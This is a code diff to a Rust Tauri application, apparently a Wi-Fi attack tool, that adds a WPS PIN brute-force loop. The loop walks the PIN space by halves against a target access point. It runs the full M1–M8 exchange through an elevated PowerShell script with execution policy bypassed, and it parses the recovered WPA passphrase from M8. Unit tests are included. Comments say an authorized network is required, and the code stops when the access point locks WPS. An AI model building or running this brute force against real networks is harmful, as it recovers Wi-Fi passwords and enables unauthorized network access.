@@ -16,6 +16,7 @@
 // El firmware rt2870.bin se resuelve junto a los exes.
 use serde::Serialize;
 use tauri::command;
+use tauri::Emitter;
 
 // Un solo rebind WinUSB a la vez. El cazador automático y un ataque manual
 // pueden pedir captura a la vez; dos rebinds simultáneos del mismo device
@@ -1721,7 +1722,7 @@ pub async fn aic_wps_scan(
     seconds: Option<u64>,
 ) -> Result<Vec<crate::commands::WashEntry>, String> {
     if freqs.trim().is_empty() { return Err("indica frecuencias MHz reales para WPS".into()); }
-    let secs = seconds.unwrap_or_else(|| crate::lab_config::num("clientsScan.secondsPerFreq", 6));
+    let secs = seconds.unwrap_or_else(|| crate::app_config::num("clientsScan.secondsPerFreq", 6));
     let mon = aic_mon_capture(freqs, Some(secs), None).await;
     if mon.pcap.is_empty() { return Err(mon.message); }
     let bytes = std::fs::read(&mon.pcap).map_err(|e| format!("leer pcap AIC WPS: {e}"))?;
@@ -1738,9 +1739,19 @@ pub(crate) struct WpsProbeSummary {
     pub m2: bool,
     pub m3: bool,
     pub m4: bool,
+    pub m5: bool,
+    pub m6: bool,
+    pub m7: bool,
+    pub m8: bool,
+    pub cred: bool,
     pub cfg_error: Option<u16>,
     pub eap_fail: bool,
+    pub eap_success: bool,
     pub arg_error: bool,
+    pub attempts: u64,
+    /// `single`, `credential`, `exhausted`, `max_attempts`, `locked`,
+    /// `cancelled`, `unassociated`, `aborted`... (token `loop=` del worker).
+    pub loop_kind: String,
 }
 
 /// Interpreta la línea `AIC_WPS_PROBE_RESULT` del worker. Devuelve None si no
@@ -1758,35 +1769,97 @@ pub(crate) fn parse_wps_probe_result(out: &str) -> Option<WpsProbeSummary> {
         m2: flag("m2="),
         m3: flag("m3="),
         m4: flag("m4="),
+        m5: flag("m5="),
+        m6: flag("m6="),
+        m7: flag("m7="),
+        m8: flag("m8="),
+        cred: flag("cred="),
         cfg_error: get("cfg_error=")
             .and_then(|v| v.strip_prefix("Some("))
             .and_then(|v| v.strip_suffix(')'))
             .and_then(|v| v.parse::<u16>().ok()),
         eap_fail: flag("eap_fail="),
+        eap_success: flag("eap_success="),
         arg_error: get("error=").is_some(),
+        attempts: get("attempts=").and_then(|v| v.parse().ok()).unwrap_or(0),
+        loop_kind: get("loop=").unwrap_or("").to_string(),
+    })
+}
+
+/// Credencial real parseada de `AIC_WPS_CRED` (solo si M8 la entregó).
+#[derive(Serialize, Clone, Debug, PartialEq, Eq)]
+pub struct AicWpsCredential {
+    pub ssid: String,
+    /// PSK como texto si es UTF-8 válido; si no, representación hex.
+    pub psk: String,
+    pub psk_hex: String,
+    pub auth_type: u16,
+    pub encr_type: u16,
+}
+
+fn decode_hex(s: &str) -> Option<Vec<u8>> {
+    if s.len() % 2 != 0 {
+        return None;
+    }
+    (0..s.len())
+        .step_by(2)
+        .map(|i| u8::from_str_radix(s.get(i..i + 2)?, 16).ok())
+        .collect()
+}
+
+/// Interpreta la línea `AIC_WPS_CRED` (hex, sin ambigüedad de comillas).
+fn parse_wps_credential(out: &str) -> Option<AicWpsCredential> {
+    let line = out.lines().find(|l| l.contains("AIC_WPS_CRED "))?;
+    let toks: Vec<&str> = line.split_whitespace().collect();
+    let get = |k: &str| toks.iter().find_map(|t| t.strip_prefix(k));
+    let ssid_hex = get("ssid_hex=")?;
+    let psk_hex = get("psk_hex=")?;
+    let psk_bytes = decode_hex(psk_hex)?;
+    if psk_bytes.is_empty() {
+        return None;
+    }
+    let ssid_bytes = decode_hex(ssid_hex)?;
+    let psk = match String::from_utf8(psk_bytes) {
+        Ok(s) => s,
+        Err(_) => format!("hex:{psk_hex}"),
+    };
+    Some(AicWpsCredential {
+        ssid: String::from_utf8_lossy(&ssid_bytes).into_owned(),
+        psk,
+        psk_hex: psk_hex.to_string(),
+        auth_type: get("auth=").and_then(|v| v.parse().ok()).unwrap_or(0),
+        encr_type: get("encr=").and_then(|v| v.parse().ok()).unwrap_or(0),
     })
 }
 
 #[derive(Serialize)]
 pub struct AicWpsProbeResult {
+    /// Solo `true` con PSK real parseada de M8 (regla E0-46: la mitad 1ª no es éxito).
     pub success: bool,
-    /// M4 sin ConfigError = la PRIMERA mitad del PIN fue aceptada. El worker no
-    /// completa M5-M8, así que no prueba la segunda mitad ni obtiene la PSK.
+    /// M4 sin ConfigError = la PRIMERA mitad del PIN fue aceptada.
     pub pin_first_half_ok: bool,
     pub associated: bool,
     pub m2: bool,
     pub m3: bool,
     pub m4: bool,
+    pub m5: bool,
+    pub m6: bool,
+    pub m7: bool,
+    pub m8: bool,
+    pub eap_success: bool,
+    pub setup_locked: bool,
     pub cfg_error: Option<u16>,
+    pub credential: Option<AicWpsCredential>,
     pub restored_vendor: bool,
     pub message: String,
     pub output: String,
 }
 
-/// E0-44: UN intento de PIN WPS con el AIC8800D80 (enrollee nativo, sin Npcap).
-/// Requiere red propia/autorizada: la UI exige confirmación explícita antes de
-/// llamar. No promete la PSK: el prototipo llega a M3/M4 (verificación de la
-/// primera mitad del PIN); M5-M8 queda pendiente.
+/// E0-44/E0-46: UN intento de PIN WPS con el AIC8800D80 (enrollee nativo,
+/// sin Npcap). Requiere red propia/autorizada: la UI exige confirmación
+/// explícita antes de llamar. Recorre M1-M8 en el worker; éxito SOLO con la
+/// PSK real parseada de la credencial de M8. Si la asociación 802.11 no
+/// completa se reporta tal cual (bloqueo medido del AIC en Windows).
 #[command]
 pub async fn aic_wps_probe(
     bssid: String,
@@ -1796,7 +1869,9 @@ pub async fn aic_wps_probe(
 ) -> AicWpsProbeResult {
     let fail = |msg: String| AicWpsProbeResult {
         success: false, pin_first_half_ok: false, associated: false,
-        m2: false, m3: false, m4: false, cfg_error: None,
+        m2: false, m3: false, m4: false, m5: false, m6: false,
+        m7: false, m8: false, eap_success: false, setup_locked: false,
+        cfg_error: None, credential: None,
         restored_vendor: false, message: msg, output: String::new(),
     };
     let bssid = bssid.trim().to_lowercase();
@@ -1879,37 +1954,396 @@ pub async fn aic_wps_probe(
     if sum.arg_error {
         return AicWpsProbeResult {
             success: false, pin_first_half_ok: false, associated: sum.associated,
-            m2: sum.m2, m3: sum.m3, m4: sum.m4, cfg_error: sum.cfg_error,
-            restored_vendor, message: "❌ El worker rechazó los argumentos (PIN/SSID)".into(),
+            m2: sum.m2, m3: sum.m3, m4: sum.m4, m5: sum.m5, m6: sum.m6,
+            m7: sum.m7, m8: sum.m8, eap_success: sum.eap_success,
+            setup_locked: sum.cfg_error == Some(15), cfg_error: sum.cfg_error,
+            credential: None, restored_vendor,
+            message: "❌ El worker rechazó los argumentos (PIN/SSID)".into(),
             output: combined,
         };
     }
+    let credential = parse_wps_credential(&combined);
+    let success = credential.as_ref().map(|c| !c.psk.is_empty()).unwrap_or(false);
     let pin_first_half_ok = sum.m4 && sum.cfg_error == Some(0);
-    let message = if !sum.associated {
-        "⚠️ Asociación 802.11 NO completada. Es el bloqueo medido del AIC en Windows (MLME/firmware): sin asociación no hay EAPOL y no se puede hablar de PIN. NO se simula.".to_string()
+    let setup_locked = sum.cfg_error == Some(15);
+    let message = if success {
+        let c = credential.as_ref().unwrap();
+        format!("✅ PSK recuperada (M8): SSID '{}' PSK '{}'.", c.ssid, c.psk)
+    } else if !sum.associated {
+        "⚠️ Asociación 802.11 NO completada. Sin enlace no hay EAPOL ni bucle PIN. Bloqueo medido: AIC monitor TX sin ACK de hardware (el AP ignora AssocReq) y AIC SM_CONNECT aborta pre-auth (IND status=1 / sin IND); Reaver.exe en Windows no es alternativa porque Npcap #85 bloquea la inyección TX. Vía a probar en campo: rt3070_wps (USB crudo RT3070, radio sana, sin FIRMWARE(8)) o WSL2+reaver con USB passthrough real. No se simula.".to_string()
+    } else if setup_locked {
+        "❌ El AP tiene WPS bloqueado (ConfigError=15 SETUP_LOCKED); no seguir insistiendo sin desbloqueo.".into()
     } else if sum.eap_fail {
         "❌ El AP terminó el EAP con failure (WPS rechazado o intento bloqueado).".into()
     } else if !sum.m2 {
         "⚠️ Asociado, pero el AP no envió M2 (no respondió al M1 WPS).".into()
     } else if !sum.m3 {
         "⚠️ M2 recibido, pero no se pudo completar M3 (cripto/atributos). No se envía PIN a ciegas.".into()
-    } else if pin_first_half_ok {
-        "✅ M4 sin ConfigError: la PRIMERA mitad del PIN es correcta. El worker no completa M5–M8, así que no prueba la segunda mitad ni obtiene la PSK.".into()
+    } else if !sum.m4 {
+        "⚠️ M3 enviado, pero el AP no envió M4.".into()
+    } else if !pin_first_half_ok {
+        format!("❌ PIN rechazado en M4 (cfg_error={:?}).", sum.cfg_error)
+    } else if !sum.m5 {
+        "⚠️ Primera mitad del PIN aceptada (M4), pero no se pudo/envió M5.".into()
+    } else if !sum.m6 {
+        "⚠️ M4 ok y M5 enviado, pero el AP no envió M6: segunda mitad sin probar.".into()
+    } else if !sum.m7 {
+        "⚠️ M6 recibido (segunda mitad ok), pero no se pudo/envió M7.".into()
+    } else if !sum.m8 {
+        "⚠️ M7 enviado, pero el AP no envió M8: sin credencial no hay PSK.".into()
+    } else if sum.m8 && !sum.cred {
+        "⚠️ M8 recibido, pero la credencial no se pudo descifrar/parsear: no hay PSK.".into()
     } else {
-        format!("❌ PIN rechazado (cfg_error={:?}).", sum.cfg_error)
+        "⚠️ Flujo M1–M8 sin credencial parseada: no se da por éxito.".into()
     };
     AicWpsProbeResult {
-        success: pin_first_half_ok,
+        success,
         pin_first_half_ok,
         associated: sum.associated,
-        m2: sum.m2, m3: sum.m3, m4: sum.m4,
-        cfg_error: sum.cfg_error,
+        m2: sum.m2, m3: sum.m3, m4: sum.m4, m5: sum.m5, m6: sum.m6,
+        m7: sum.m7, m8: sum.m8, eap_success: sum.eap_success,
+        setup_locked, cfg_error: sum.cfg_error,
+        credential,
         restored_vendor,
         message,
         output: combined,
     }
 }
 
+// ── E0-46 F4: bucle de PIN WPS nativo (mitades, progreso y cancelación) ──────
+
+#[derive(Serialize, Clone, Debug, PartialEq, Eq)]
+pub struct AicWpsLoopResult {
+    /// Solo `true` con PSK real parseada del Credential de M8.
+    pub success: bool,
+    pub cancelled: bool,
+    /// credential | cancelled | locked | max_attempts | exhausted | unassociated | aborted | error
+    pub status: String,
+    pub attempts: u64,
+    pub max_attempts: u64,
+    pub associated: bool,
+    pub setup_locked: bool,
+    pub cfg_error: Option<u16>,
+    pub credential: Option<AicWpsCredential>,
+    pub restored_vendor: bool,
+    pub message: String,
+    pub output: String,
+}
+
+#[derive(Debug, Default, PartialEq, Eq)]
+pub(crate) struct WpsProgressLine {
+    pub attempt: u64,
+    pub max: u64,
+    pub pin: String,
+    pub outcome: String,
+    pub m4: bool,
+    pub m6: bool,
+}
+
+/// Interpreta UNA línea del fichero de progreso del worker (`attempt=… max=…
+/// pin=******** outcome=… m4=… m6=…`). El PIN va SIEMPRE enmascarado por el
+/// worker; este parser no acepta dígitos crudos como PIN.
+pub(crate) fn parse_wps_progress_line(line: &str) -> Option<WpsProgressLine> {
+    let line = line.trim();
+    if line.is_empty() || !line.contains("attempt=") {
+        return None;
+    }
+    let toks: Vec<&str> = line.split_whitespace().collect();
+    let get = |k: &str| toks.iter().find_map(|t| t.strip_prefix(k));
+    let attempt = get("attempt=").and_then(|v| v.parse::<u64>().ok())?;
+    let max = get("max=").and_then(|v| v.parse::<u64>().ok()).unwrap_or(0);
+    let pin = get("pin=").unwrap_or("********").to_string();
+    if pin.chars().any(|c| c.is_ascii_digit()) {
+        return None;
+    }
+    let outcome = get("outcome=").unwrap_or("inconcluso").to_string();
+    let flag = |k: &str| get(k).map(|v| v == "true").unwrap_or(false);
+    Some(WpsProgressLine {
+        attempt,
+        max,
+        pin,
+        outcome,
+        m4: flag("m4="),
+        m6: flag("m6="),
+    })
+}
+
+pub(crate) fn wps_progress_message(p: &WpsProgressLine) -> String {
+    let base = match p.outcome.as_str() {
+        "primera_mitad_rechazada" => "primera mitad rechazada en M4; pasa a la siguiente P1",
+        "segunda_mitad_rechazada" => "primera mitad M4 aceptada; segunda rechazada en M6; siguiente P2 de la misma P1",
+        "credencial" => "M8 con credencial recibida; validando PSK real",
+        "bloqueado" => "el AP bloqueó WPS (ConfigError=15/login); bucle detenido",
+        "cancelado" => "cancelado por el usuario; sin PSK",
+        _ => "inconcluso (timeout/transporte): no se trata como PIN incorrecto; bucle detenido",
+    };
+    if p.max > 0 {
+        format!("WPS PIN intento {}/{} (PIN {}): {}.", p.attempt, p.max, p.pin, base)
+    } else {
+        format!("WPS PIN intento {} (PIN {}): {}.", p.attempt, p.pin, base)
+    }
+}
+
+fn wps_temp_paths() -> (std::path::PathBuf, std::path::PathBuf) {
+    let tmp = std::env::temp_dir();
+    let pid = std::process::id();
+    (
+        tmp.join(format!("uifipill_wps_progress_{pid}.log")),
+        tmp.join(format!("uifipill_wps_cancel_{pid}.flag")),
+    )
+}
+
+fn emit_wps_progress(app: &tauri::AppHandle, progress: &std::path::Path, seen: &mut usize) {
+    let Ok(text) = std::fs::read_to_string(progress) else { return };
+    let mut lines: Vec<&str> = text.lines().collect();
+    if !text.ends_with('\n') && !lines.is_empty() {
+        lines.pop(); // línea a medio escribir: se procesará en el siguiente sondeo
+    }
+    if lines.len() <= *seen {
+        return;
+    }
+    for line in lines.iter().skip(*seen) {
+        if let Some(p) = parse_wps_progress_line(line) {
+            let msg = wps_progress_message(&p);
+            let _ = app.emit("wps-progress", serde_json::json!({
+                "phase": "attempt",
+                "attempt": p.attempt,
+                "max": p.max,
+                "pin": p.pin,
+                "outcome": p.outcome,
+                "m4": p.m4,
+                "m6": p.m6,
+                "message": msg,
+            }));
+        }
+    }
+    *seen = lines.len();
+}
+
+fn wps_stop_reason(out: &str) -> Option<String> {
+    let line = out.lines().find(|l| l.contains("AIC_WPS_LOOP_STOP"))?;
+    line.split_once("reason=").map(|(_, v)| v.trim().to_string())
+}
+
+/// E0-46 F4: recorre el espacio PIN por mitades (P1/P2) reutilizando el enlace
+/// asociado; cada intento es M1–M8 real. Éxito SOLO con PSK real de M8; parada
+/// ante ConfigError=15 (lockout), cancelación, tope o fallo de transporte (sin
+/// marcar el PIN como incorrecto). Límites en `config/uifipill.json` (`wps`).
+#[command]
+pub async fn aic_wps_pin_loop(
+    app: tauri::AppHandle,
+    bssid: String,
+    freq: u16,
+    ssid: String,
+    start_p1: Option<u16>,
+    start_p2: Option<u16>,
+) -> AicWpsLoopResult {
+    let max_attempts_cfg = crate::app_config::num("wps.maxAttempts", 100).clamp(1, 1_000_000);
+    let fail = |msg: String| AicWpsLoopResult {
+        success: false,
+        cancelled: false,
+        status: "error".into(),
+        attempts: 0,
+        max_attempts: max_attempts_cfg,
+        associated: false,
+        setup_locked: false,
+        cfg_error: None,
+        credential: None,
+        restored_vendor: false,
+        message: msg,
+        output: String::new(),
+    };
+    let bssid = bssid.trim().to_lowercase();
+    if !is_mac(&bssid) { return fail("❌ BSSID inválido".into()); }
+    if !(2412..=5865).contains(&freq) {
+        return fail("❌ Frecuencia fuera de 2,4/5 GHz (2412–5865 MHz)".into());
+    }
+    let ssid = ssid.trim().to_string();
+    if ssid.is_empty() || ssid.len() > 32 {
+        return fail("❌ SSID vacío o > 32 bytes".into());
+    }
+    let p1 = start_p1.unwrap_or(0);
+    let p2 = start_p2.unwrap_or(0);
+    if p1 > 9999 || p2 > 999 {
+        return fail("❌ Rango de reanudación inválido: P1 0000–9999 y P2 000–999".into());
+    }
+    let pin_delay_ms = crate::app_config::num("wps.pinDelayMs", 200).min(60_000);
+    let step_timeout_ms = crate::app_config::num("wps.stepTimeoutMs", 15_000).clamp(1_000, 120_000);
+    let max_attempts = max_attempts_cfg;
+
+    let root = match usb_tx_root() {
+        Some(d) => d,
+        None => return fail("❌ Binarios usb_tx no encontrados (aic_fw.exe). Compila driver_re/usb_tx.".into()),
+    };
+    let exe = match usb_tx_exe("aic_fw.exe") { Ok(e) => e, Err(e) => return fail(e) };
+    let script = [
+        root.join("aic_deauth.ps1"),
+        root.join("..").join("driver_re").join("usb_tx").join("aic_deauth.ps1"),
+    ].into_iter().find(|p| p.exists())
+      .or_else(|| std::env::var("CARGO_MANIFEST_DIR").ok().and_then(|m|
+            std::path::Path::new(&m).parent().map(|w| w.join("driver_re").join("usb_tx").join("aic_deauth.ps1")))
+          .filter(|p| p.exists()))
+      .map(|p| p.to_string_lossy().into_owned())
+      .unwrap_or_else(|| root.join("aic_deauth.ps1").to_string_lossy().into_owned());
+    if !std::path::Path::new(&script).exists() {
+        return fail(format!("❌ aic_deauth.ps1 no encontrado (buscado en {})", root.display()));
+    }
+    let usb_inf = {
+        let cands = [
+            root.join("aic_winusb_pkg").join("aic8800_winusb.inf"),
+            root.join("aic8800_winusb.inf"),
+        ];
+        cands.iter().find(|p| p.exists()).map(|p| p.to_string_lossy().into_owned()).unwrap_or_default()
+    };
+    let ssid_hex: String = ssid.as_bytes().iter().map(|b| format!("{b:02X}")).collect();
+    let log = "C:\\Users\\Public\\aic_deauth_app.log";
+    let result_file = "C:\\Users\\Public\\aic_deauth_app.result";
+    let (progress_file, cancel_file) = wps_temp_paths();
+    let progress_s = progress_file.to_string_lossy().into_owned();
+    let cancel_s = cancel_file.to_string_lossy().into_owned();
+
+    let q = |s: &str| s.replace('\'', "''");
+    let pin_arg = format!("auto:{p1}:{p2}");
+    let inner = format!(
+        "& '{}' -Mode wpsprobe -Bssid '{}' -Freq {} -SsidHex '{}' -Pin '{}' \
+         -WpsMaxAttempts {} -WpsDelayMs {} -WpsStepTimeoutMs {} \
+         -ProgressPath '{}' -CancelPath '{}' \
+         -Exe '{}' -UsbInf '{}' -LogPath '{}' -ResultPath '{}'",
+        q(&script), q(&bssid), freq, q(&ssid_hex), pin_arg,
+        max_attempts, pin_delay_ms, step_timeout_ms,
+        q(&progress_s), q(&cancel_s),
+        q(&exe), q(&usb_inf), q(log), q(result_file),
+    );
+
+    let _guard = aic_lock().lock().await;
+    let _ = std::fs::remove_file(&cancel_file);
+    let _ = std::fs::remove_file(&progress_file);
+    let _ = std::fs::remove_file(result_file);
+    let _ = std::fs::remove_file(format!("{result_file}.out"));
+    let _ = std::fs::remove_file(format!("{result_file}.code"));
+
+    let emit_phase = |phase: &str, message: String, extra: serde_json::Value| {
+        let mut payload = serde_json::json!({
+            "phase": phase,
+            "attempt": 0,
+            "max": max_attempts,
+            "pin": "********",
+            "message": message,
+        });
+        if let (Some(dst), Some(src)) = (payload.as_object_mut(), extra.as_object()) {
+            for (k, v) in src {
+                dst.insert(k.clone(), v.clone());
+            }
+        }
+        let _ = app.emit("wps-progress", payload);
+    };
+    emit_phase("starting", format!("Lanzando bucle WPS PIN por mitades desde P1 {:04}/P2 {:03} (tope {} intentos; acepta UAC).", p1, p2, max_attempts), serde_json::json!({}));
+
+    let mut cmd = crate::process_util::hidden_command("powershell.exe");
+    cmd.args(["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &inner])
+        .stdout(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null());
+    let mut child = match cmd.spawn() {
+        Ok(c) => c,
+        Err(e) => return fail(format!("❌ No se pudo lanzar elevación (UAC): {e}")),
+    };
+    let mut seen_lines = 0usize;
+    let exit_status = loop {
+        emit_wps_progress(&app, &progress_file, &mut seen_lines);
+        match child.try_wait() {
+            Ok(Some(st)) => break Some(st),
+            Ok(None) => {
+                tokio::time::sleep(std::time::Duration::from_millis(250)).await;
+            }
+            Err(_) => break None,
+        }
+    };
+    emit_wps_progress(&app, &progress_file, &mut seen_lines);
+    let _ = std::fs::remove_file(&progress_file);
+    let _ = std::fs::remove_file(&cancel_file);
+    let _ = exit_status;
+
+    let result_code = read_result_text(result_file)
+        .and_then(|s| s.strip_prefix("result=").map(|v| v.to_string()))
+        .and_then(|v| v.parse::<i32>().ok());
+    let output = std::fs::read_to_string(format!("{result_file}.out")).unwrap_or_default();
+    let log_text = std::fs::read_to_string(log).unwrap_or_default();
+    let combined = if output.is_empty() { log_text.clone() } else { format!("{output}\n--- log ---\n{log_text}") };
+    let mut restored_vendor = log_text.contains("Vendor restored:");
+    let result_code = match result_code {
+        Some(c) => c,
+        None => return fail(format!("❌ El script elevado no produjo resultado (¿UAC cancelado?). Log: {log}")),
+    };
+    if !restored_vendor && result_code == 2 && retry_vendor_restore_once().await {
+        restored_vendor = true;
+    }
+    let Some(sum) = parse_wps_probe_result(&combined) else {
+        return fail(format!("❌ Sin línea AIC_WPS_PROBE_RESULT (result={result_code}). Log: {log}\n{combined}"));
+    };
+    if sum.arg_error {
+        let mut r = fail("❌ El worker rechazó los argumentos (rango PIN/SSID)".into());
+        r.output = combined;
+        r.restored_vendor = restored_vendor;
+        return r;
+    }
+    let credential = parse_wps_credential(&combined);
+    let success = credential.as_ref().map(|c| !c.psk.is_empty()).unwrap_or(false);
+    let status = if success {
+        "credential".to_string()
+    } else {
+        match sum.loop_kind.as_str() {
+            "" | "single" | "credential" => "aborted".to_string(),
+            other => other.to_string(),
+        }
+    };
+    let cancelled = status == "cancelled";
+    let setup_locked = status == "locked" || sum.cfg_error == Some(15);
+    let attempts = sum.attempts;
+    let stop_reason = wps_stop_reason(&combined);
+    let message = if success {
+        let c = credential.as_ref().unwrap();
+        format!("✅ PSK recuperada de M8 tras {} intento(s): SSID '{}' PSK '{}'.", attempts, c.ssid, c.psk)
+    } else if cancelled {
+        format!("⏹ Bucle cancelado por el usuario tras {} intento(s). No hay PSK; la antena se restaura (vendor={}).", attempts, restored_vendor)
+    } else if setup_locked {
+        format!("❌ WPS bloqueado por el AP (ConfigError=15 SETUP_LOCKED) tras {} intento(s): bucle detenido, no se insiste.", attempts)
+    } else if status == "max_attempts" {
+        format!("⚠️ Tope de {} intento(s) alcanzado sin PSK real. No se declara éxito; puedes reanudar desde otro P1/P2.", attempts)
+    } else if status == "exhausted" {
+        format!("⚠️ Espacio PIN agotado (P1 0000–9999 / P2 000–999) sin PSK real tras {} intento(s).", attempts)
+    } else if !sum.associated || status == "unassociated" {
+        "⚠️ Asociación 802.11 NO completada: sin enlace no hay EAPOL ni bucle PIN. Bloqueo medido: AIC monitor TX sin ACK de hardware (el AP ignora AssocReq) y AIC SM_CONNECT aborta pre-auth (IND status=1 / sin IND); Reaver.exe en Windows no es alternativa porque Npcap #85 bloquea la inyección TX. Vía a probar en campo: rt3070_wps (USB crudo RT3070, radio sana, sin FIRMWARE(8)) o WSL2+reaver con USB passthrough real. No se simula.".to_string()
+    } else if let Some(reason) = stop_reason {
+        format!("⚠️ Bucle detenido sin PSK ({}). No se marca el PIN como incorrecto ni se simula éxito.", reason)
+    } else if sum.eap_fail {
+        "⚠️ EAP failure del AP durante el intento; sin PSK real no hay éxito.".into()
+    } else {
+        format!("⚠️ Bucle terminado sin credencial M8 parseable (loop={}). No se declara éxito.", if sum.loop_kind.is_empty() { "?" } else { sum.loop_kind.as_str() })
+    };
+    AicWpsLoopResult {
+        success,
+        cancelled,
+        status,
+        attempts,
+        max_attempts,
+        associated: sum.associated,
+        setup_locked,
+        cfg_error: sum.cfg_error,
+        credential,
+        restored_vendor,
+        message,
+        output: combined,
+    }
+}
+
+/// E0-46 F4: solicita Detener al bucle WPS en curso. El worker comprueba el
+/// fichero de cancelación entre lecturas/intentos y sale con estado
+/// `cancelled`; el script restaura el vendor en su `finally`. No simula nada.
+#[command]
+pub fn aic_wps_cancel() -> bool {
+    let (_, cancel_file) = wps_temp_paths();
+    std::fs::write(&cancel_file, "1").is_ok()
+}
 // ── E0-32b: escaneo read-only de clientes AIC8800D80 (sin TX) ────────────────
 
 #[derive(Serialize)]
@@ -2459,6 +2893,31 @@ mod tests {
         let arg = "AIC_WPS_PROBE_RESULT error=arg_inv pin=123 ssid_len=0";
         assert!(parse_wps_probe_result(arg).expect("resultado").arg_error);
         assert!(parse_wps_probe_result("ruido sin resultado").is_none());
+    }
+
+    #[test]
+    fn wps_probe_full_flow_and_credential_parsing() {
+        let out = concat!(
+            "AIC_WPS_PROBE_RESULT assoc=Some(0) identity=true m1=true m2=true pubr_len=192 ",
+            "m3=true m4=true cfg_error=Some(0) eap_fail=false data_ap=3 ",
+            "m5=true m6=true m7=true m8=true cred=true eap_success=true\n",
+            "AIC_WPS_CRED ssid_hex=54657374 psk_hex=736563726574313233 auth=32 encr=8\n"
+        );
+        let s = parse_wps_probe_result(out).expect("resultado");
+        assert!(s.m5 && s.m6 && s.m7 && s.m8 && s.cred && s.eap_success);
+        let c = parse_wps_credential(out).expect("credencial");
+        assert_eq!(c.ssid, "Test");
+        assert_eq!(c.psk, "secret123");
+        assert_eq!(c.psk_hex, "736563726574313233");
+        assert_eq!(c.auth_type, 32);
+        assert_eq!(c.encr_type, 8);
+
+        // Sin línea AIC_WPS_CRED, o con hex/PSK inválida, no hay credencial.
+        let only_summary = "AIC_WPS_CREDENTIAL ssid=\"Test\" psk=\"secret123\" psk_hex=736563726574313233 auth=32 encr=8";
+        assert!(parse_wps_credential(only_summary).is_none());
+        assert!(parse_wps_credential("AIC_WPS_CRED ssid_hex=5 psk_hex=736563726574313233").is_none());
+        assert!(parse_wps_credential("AIC_WPS_CRED ssid_hex=54657374 psk_hex=zz").is_none());
+        assert!(parse_wps_credential("AIC_WPS_CRED ssid_hex=54657374 psk_hex=").is_none());
     }
 }
 
